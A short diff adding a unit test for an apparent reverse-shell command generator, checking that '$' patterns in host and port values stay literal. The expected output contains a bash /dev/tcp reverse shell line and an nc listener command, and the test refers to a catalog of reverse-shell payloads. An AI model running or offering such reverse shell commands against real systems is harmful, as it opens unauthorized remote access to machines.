@@ -71,6 +71,13 @@ describe('pilot adapters', () => {
       expect(ADAPTERS.revshell.run({ ...input, payload: 'nope' }).error).toBeTruthy()
     })
 
+    it('keeps $ patterns in LHOST and LPORT literal', () => {
+      expect(ADAPTERS.revshell.run({ ...input, lhost: 'a$&b', lport: "$'1$`" })).toEqual({
+        output: "bash -i >& /dev/tcp/a$&b/$'1$` 0>&1\n\nListener\nnc -lvnp $'1$`",
+      })
+      expect(ADAPTERS.revshell.run({ ...input, lhost: '$$' }).output).toContain('/dev/tcp/$$/4444')
+    })
+
     it('offers every payload and listener in catalog order', () => {
       const [payloadField, , , listenerField] = ADAPTERS.revshell.fields
       const names = Object.values(reverseShellPayloads).flatMap((c) => c.payloads.map((p) => p.name))
